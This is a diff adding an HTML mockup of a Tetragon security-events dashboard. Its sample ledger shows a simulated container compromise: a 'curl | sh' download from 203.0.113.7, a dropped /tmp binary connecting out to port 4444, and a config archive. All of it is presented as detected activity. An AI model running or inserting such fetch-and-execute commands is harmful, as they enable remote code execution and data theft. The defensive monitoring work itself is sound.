@@ -1,0 +1,163 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Events</title>
+<script src="./support.js"></script>
+</head>
+<body>
+<x-dc>
+<helmet>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500&amp;family=IBM+Plex+Sans:wght@400;600&amp;family=Jost:wght@500&amp;family=Noto+Sans+JP:wght@500&amp;display=swap">
+<style>
+body{margin:0}
+a{color:#8db9f7}a:hover{color:#e9e9ec}
+</style>
+</helmet>
+<div style="box-sizing: border-box; min-height: 1000px; display: flex; flex-direction: column; background: #151619; color: #e9e9ec; font-family: 'IBM Plex Sans', system-ui, sans-serif; font-size: 14px; line-height: 20px">
+<dc-import name="Topbar" hint-size="100%,48px"></dc-import>
+<div style="display: flex; flex-wrap: wrap; flex-grow: 1">
+<div style="flex: 1 0 232px; max-width: 232px; background: #1a1b1e; border-right: 1px solid #2a2b30">
+<dc-import name="Sidebar" active="events" hint-size="232px,952px"></dc-import>
+</div>
+<main style="flex: 999 1 560px; min-width: 0; box-sizing: border-box; padding: 24px; display: flex; flex-direction: column; gap: 16px; background-image: radial-gradient(circle, #25262b 1px, transparent 1.5px); background-size: 24px 24px">
+
+<div style="display: flex; flex-wrap: wrap; align-items: center; gap: 12px">
+<span lang="ja" aria-hidden="true" style="width: 32px; height: 32px; box-sizing: border-box; display: inline-flex; align-items: center; justify-content: center; border: 1.5px solid #e9e9ec; font-family: 'Noto Sans JP', sans-serif; font-size: 18px; line-height: 1; font-weight: 500">見</span>
+<h1 style="margin: 0; flex-grow: 1; font-family: 'Jost', 'Avenir Next', system-ui, sans-serif; font-size: 24px; line-height: 30px; font-weight: 500">Events</h1>
+<span style="display: inline-flex; align-items: center; gap: 6px; color: #8db9f7; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px; line-height: 20px"><span style="width: 7px; height: 7px; background: #8db9f7"></span>live, 412 a minute</span>
+<button type="button" style="display: inline-flex; align-items: center; gap: 8px; height: 32px; padding: 0 12px; border-radius: 2px; border: 1px solid #74767e; background: #151619; color: #e9e9ec; font-family: inherit; font-size: 14px; line-height: 20px; cursor: pointer"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" aria-hidden="true"><path d="M8 5v14M16 5v14"></path></svg>Hold the stream</button>
+</div>
+
+<div style="display: flex; flex-wrap: wrap; align-items: flex-end; gap: 12px; padding: 12px 16px; background: #1a1b1e; border: 1px solid #2a2b30">
+<div style="flex: 3 1 320px; min-width: 0; display: flex; flex-direction: column; gap: 4px">
+<label for="ev-filter" style="font-size: 11px; line-height: 16px; font-weight: 600; letter-spacing: 0.06em; text-transform: uppercase; color: #a3a4ab">Filter, evaluated inside Tetragon</label>
+<div style="display: flex; align-items: center; gap: 8px; height: 32px; box-sizing: border-box; padding: 0 10px; border: 1px solid #74767e; border-radius: 2px; background: #111113">
+<svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#a3a4ab" stroke-width="1.5" aria-hidden="true"><path d="M4 5h16l-6 7v7l-4-2v-5z"></path></svg>
+<input id="ev-filter" type="text" value="process.docker.startsWith('9c41') &amp;&amp; process.in_init_tree" style="flex-grow: 1; min-width: 0; height: 28px; padding: 0; border: 0; outline: 0; background: transparent; color: #e9e9ec; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px; line-height: 20px">
+</div>
+</div>
+<div style="flex: 1 1 150px; display: flex; flex-direction: column; gap: 4px">
+<label for="ev-type" style="font-size: 11px; line-height: 16px; font-weight: 600; letter-spacing: 0.06em; text-transform: uppercase; color: #a3a4ab">Kind</label>
+<select id="ev-type" style="height: 32px; padding: 0 8px; border-radius: 2px; border: 1px solid #74767e; background: #111113; color: #e9e9ec; font-family: inherit; font-size: 14px"><option>Every kind</option><option>exec</option><option>exit</option><option>kprobe</option><option>lsm</option></select>
+</div>
+<div style="flex: 1 1 150px; display: flex; flex-direction: column; gap: 4px">
+<label for="ev-policy" style="font-size: 11px; line-height: 16px; font-weight: 600; letter-spacing: 0.06em; text-transform: uppercase; color: #a3a4ab">Policy</label>
+<select id="ev-policy" style="height: 32px; padding: 0 8px; border-radius: 2px; border: 1px solid #74767e; background: #111113; color: #e9e9ec; font-family: inherit; font-size: 14px"><option>Every policy</option><option>container-exec-watch</option><option>tmp-binary-connect</option><option>shadow-write-guard</option></select>
+</div>
+<div style="flex: 1 1 150px; display: flex; flex-direction: column; gap: 4px">
+<label for="ev-sev" style="font-size: 11px; line-height: 16px; font-weight: 600; letter-spacing: 0.06em; text-transform: uppercase; color: #a3a4ab">Severity</label>
+<select id="ev-sev" style="height: 32px; padding: 0 8px; border-radius: 2px; border: 1px solid #74767e; background: #111113; color: #e9e9ec; font-family: inherit; font-size: 14px"><option>Every severity</option><option>Medium and above</option><option>Critical only</option></select>
+</div>
+</div>
+
+<div style="display: flex; flex-wrap: wrap; gap: 16px; align-items: flex-start">
+<section aria-label="Ledger" style="flex: 3 1 560px; min-width: 0; background: #1a1b1e; border: 1px solid #2a2b30">
+<div style="overflow-x: auto">
+<div role="table" aria-label="Event ledger" style="min-width: 700px; font-variant-numeric: tabular-nums">
+<div role="row" style="display: grid; grid-template-columns: 116px 16px 86px 62px minmax(0, 1fr) 60px 20px; gap: 0 12px; padding: 8px 16px; background: #111113; font-size: 11px; line-height: 16px; font-weight: 600; letter-spacing: 0.06em; text-transform: uppercase; color: #a3a4ab">
+<div role="columnheader">Time, UTC</div>
+<div role="columnheader"></div>
+<div role="columnheader">Severity</div>
+<div role="columnheader">Kind</div>
+<div role="columnheader">Process</div>
+<div role="columnheader">PID</div>
+<div role="columnheader"></div>
+</div>
+<sc-for list="{{ events }}" as="e" hint-placeholder-count="16">
+<div role="row" style="display: grid; grid-template-columns: 116px 16px 86px 62px minmax(0, 1fr) 60px 20px; gap: 0 12px; align-items: center; min-height: 32px; padding: 0 16px; background: {{ e.rowBg }}; box-shadow: inset 2px 0 0 {{ e.rowMark }}">
+<div role="cell" style="font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 12px; line-height: 16px; color: #a3a4ab">{{ e.time }}</div>
+<div role="cell" aria-hidden="true" style="align-self: stretch; display: flex; align-items: center; justify-content: center; background: linear-gradient(#2a2b30, #2a2b30) center / 1px 100% no-repeat"><span style="width: 7px; height: 7px; background: {{ e.fg }}"></span></div>
+<div role="cell"><span style="padding: 0 6px; border: 1px solid {{ e.fg }}; background: {{ e.bg }}; color: {{ e.ink }}; font-size: 11px; line-height: 16px; font-weight: 600; letter-spacing: 0.06em; text-transform: uppercase">{{ e.sev }}</span></div>
+<div role="cell" style="font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 12px; line-height: 16px; color: #a3a4ab">{{ e.type }}</div>
+<div role="cell" style="font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px; line-height: 20px; overflow: hidden; text-overflow: ellipsis; white-space: nowrap">{{ e.proc }}</div>
+<div role="cell" style="font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 12px; line-height: 16px">{{ e.pid }}</div>
+<div role="cell">
+<sc-if value="{{ e.gap }}" hint-placeholder-val="{{ false }}">
+<svg role="img" aria-label="{{ e.gap }}" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#e9a23b" stroke-width="1.5"><title>{{ e.gap }}</title><path d="M12 3l9 9-9 9-9-9zM12 8v5M12 15.5v1"></path></svg>
+</sc-if>
+</div>
+</div>
+</sc-for>
+</div>
+</div>
+<div style="display: flex; flex-wrap: wrap; align-items: center; gap: 6px 16px; padding: 8px 16px; border-top: 1px solid #2a2b30; font-size: 12px; line-height: 16px; color: #a3a4ab">
+<span>16 of 6,180 entries in the last 15 minutes.</span>
+<span style="display: inline-flex; align-items: center; gap: 6px"><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="#e9a23b" stroke-width="1.5" aria-hidden="true"><path d="M12 3l9 9-9 9-9-9zM12 8v5M12 15.5v1"></path></svg>the entry arrived with something missing</span>
+</div>
+</section>
+
+<aside aria-label="Selected entry" style="flex: 2 1 360px; min-width: 0; padding: 20px; display: flex; flex-direction: column; gap: 16px; border: 1px solid #2a2b30; background-color: #1a1b1e; background-image: linear-gradient(#8db9f7, #8db9f7), linear-gradient(#8db9f7, #8db9f7), linear-gradient(#8db9f7, #8db9f7), linear-gradient(#8db9f7, #8db9f7), linear-gradient(#8db9f7, #8db9f7), linear-gradient(#8db9f7, #8db9f7), linear-gradient(#8db9f7, #8db9f7), linear-gradient(#8db9f7, #8db9f7); background-repeat: no-repeat; background-size: 12px 2px, 2px 12px, 12px 2px, 2px 12px, 12px 2px, 2px 12px, 12px 2px, 2px 12px; background-position: 0 0, 0 0, 100% 0, 100% 0, 0 100%, 0 100%, 100% 100%, 100% 100%">
+<div style="display: flex; flex-wrap: wrap; align-items: center; gap: 10px">
+<span style="padding: 1px 6px; background: #e27b62; border: 1px solid #e27b62; color: #151619; font-size: 11px; line-height: 16px; font-weight: 600; letter-spacing: 0.06em; text-transform: uppercase">Critical</span>
+<span style="font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 12px; line-height: 16px; color: #a3a4ab">14:02:11.482Z, kprobe on tcp_connect</span>
+</div>
+<h2 style="margin: 0; font-size: 18px; line-height: 26px; font-weight: 600">An outbound connection from a binary in /tmp</h2>
+<div style="display: flex; align-items: flex-start; gap: 8px; padding: 8px 12px; background: #111113">
+<span style="flex-grow: 1; min-width: 0; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px; line-height: 20px; overflow-wrap: anywhere">/tmp/.x/kworkerd --pool 203.0.113.7:4444</span>
+<button type="button" aria-label="Copy the command line" style="flex-shrink: 0; width: 24px; height: 20px; padding: 0; border: 0; background: transparent; color: #a3a4ab; cursor: pointer"><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.5" aria-hidden="true"><path d="M8 8h12v12H8zM4 16V4h12"></path></svg></button>
+</div>
+<dl style="margin: 0; display: grid; grid-template-columns: 112px minmax(0, 1fr); gap: 8px 12px">
+<dt style="color: #a3a4ab">PID</dt><dd style="margin: 0; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px">52714</dd>
+<dt style="color: #a3a4ab">Exec ID</dt><dd style="margin: 0; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px">…NTI3MTQ=</dd>
+<dt style="color: #a3a4ab">Parent</dt><dd style="margin: 0; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px">/bin/sh, pid 52707</dd>
+<dt style="color: #a3a4ab">User</dt><dd style="margin: 0; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px">uid 1000</dd>
+<dt style="color: #a3a4ab">Container</dt><dd style="margin: 0">checkout-api <span style="font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 12px; color: #a3a4ab">9c41d07be2a1</span></dd>
+<dt style="color: #a3a4ab">Image</dt><dd style="margin: 0; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px; overflow-wrap: anywhere">registry.example/checkout-api:2.4.1</dd>
+<dt style="color: #a3a4ab">Lineage</dt><dd style="margin: 0">Descends from the container's first process</dd>
+<dt style="color: #a3a4ab">Destination</dt><dd style="margin: 0; font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px">203.0.113.7:4444, tcp</dd>
+<dt style="color: #a3a4ab">Policy</dt><dd style="margin: 0"><a href="PolicyDetail.dc.html" style="font-family: 'IBM Plex Mono', ui-monospace, monospace; font-size: 13px">tmp-binary-connect</a></dd>
+<dt style="color: #a3a4ab">What the kernel did</dt><dd style="margin: 0; color: #e27b62; font-weight: 600">Killed the process</dd>
+</dl>
+<div style="display: flex; flex-direction: column; gap: 6px; padding-top: 14px; border-top: 1px solid #2a2b30">
+<span style="font-size: 11px; line-height: 16px; font-weight: 600; letter-spacing: 0.06em; text-transform: uppercase; color: #a3a4ab">In plain words, from the language model</span>
+<p style="margin: 0">A program that was downloaded into /tmp less than a second earlier tried to connect to the server it came from. Nothing normally runs from /tmp in this container, and its image does not contain this program.</p>
+<a href="DecisionDetail.dc.html" style="font-size: 13px; line-height: 20px">Ask the model about it</a>
+</div>
+<div style="padding: 12px 14px; background: #2c2412; display: flex; flex-direction: column; gap: 4px">
+<div style="color: #e9a23b; font-weight: 600">How far to trust this entry</div>
+<div>Credentials were recorded when the process started and may have changed since. The command line is written by the process itself and can be forged.</div>
+</div>
+<div style="display: flex; flex-wrap: wrap; gap: 8px">
+<a href="ProcessTree.dc.html" style="display: inline-flex; align-items: center; height: 32px; padding: 0 14px; border-radius: 2px; background: #e9a23b; color: #151619; font-weight: 600; text-decoration: none">See its lineage</a>
+<a href="DecisionDetail.dc.html" style="display: inline-flex; align-items: center; height: 32px; padding: 0 14px; border-radius: 2px; border: 1px solid #74767e; color: #e9e9ec; font-weight: 600; text-decoration: none">Read the case</a>
+</div>
+</aside>
+</div>
+
+</main>
+</div>
+</div>
+</x-dc>
+<script type="text/x-dc" data-dc-script data-props='{"$preview":{"width":1440,"height":1000}}'>
+class Component extends DCLogic {
+renderVals() {
+const tone = { critical: ['#e27b62', '#e27b62', '#151619'], high: ['#e27b62', 'transparent', '#e27b62'], medium: ['#e9a23b', 'transparent', '#e9a23b'], low: ['#a3a4ab', 'transparent', '#a3a4ab'] };
+const ev = (time, sev, type, proc, pid, gap, selected) => ({
+time, sev, type, proc, pid, gap: gap || '',
+fg: tone[sev][0], bg: tone[sev][1], ink: tone[sev][2],
+rowBg: selected ? '#222327' : 'transparent', rowMark: selected ? '#8db9f7' : 'transparent'
+});
+return { events: [
+ev('14:02:11.482Z', 'critical', 'kprobe', '/tmp/.x/kworkerd --pool 203.0.113.7:4444', '52714', '', true),
+ev('14:02:11.480Z', 'high', 'exec', '/tmp/.x/kworkerd --pool 203.0.113.7:4444', '52714'),
+ev('14:02:11.120Z', 'high', 'exec', '/bin/chmod +x /tmp/.x/kworkerd', '52712'),
+ev('14:02:10.990Z', 'medium', 'kprobe', '/usr/bin/curl -fsSL http://203.0.113.7/x.sh', '52706'),
+ev('14:02:10.861Z', 'high', 'exec', '/usr/bin/curl -fsSL http://203.0.113.7/x.sh', '52706'),
+ev('14:02:10.858Z', 'medium', 'exec', '/bin/sh', '52707', 'Parent not found in the process cache'),
+ev('14:02:10.855Z', 'medium', 'exec', '/bin/sh -c curl -fsSL http://203.0.113.7/x.sh | sh', '52699'),
+ev('14:01:58.214Z', 'low', 'exit', '/usr/bin/node /app/healthcheck.js', '52651'),
+ev('14:01:58.102Z', 'low', 'exec', '/usr/bin/node /app/healthcheck.js', '52651'),
+ev('14:01:28.210Z', 'low', 'exit', '/usr/bin/node /app/healthcheck.js', '52590'),
+ev('14:01:28.099Z', 'low', 'exec', '/usr/bin/node /app/healthcheck.js', '52590'),
+ev('14:00:58.207Z', 'low', 'exit', '/usr/bin/node /app/healthcheck.js', '52533'),
+ev('14:00:58.101Z', 'low', 'exec', '/usr/bin/node /app/healthcheck.js', '52533'),
+ev('14:00:41.770Z', 'medium', 'lsm', '/usr/bin/tar czf /tmp/b.tgz /app/config', '51944', 'Arguments were truncated'),
+ev('14:00:37.105Z', 'medium', 'exec', '/bin/bash -il', '51902'),
+ev('13:59:12.004Z', 'low', 'exec', '/usr/bin/node /app/server.js', '1', 'Read from procfs at startup, not observed')
+] };
+}
+}
+</script>
+</body>
+</html>
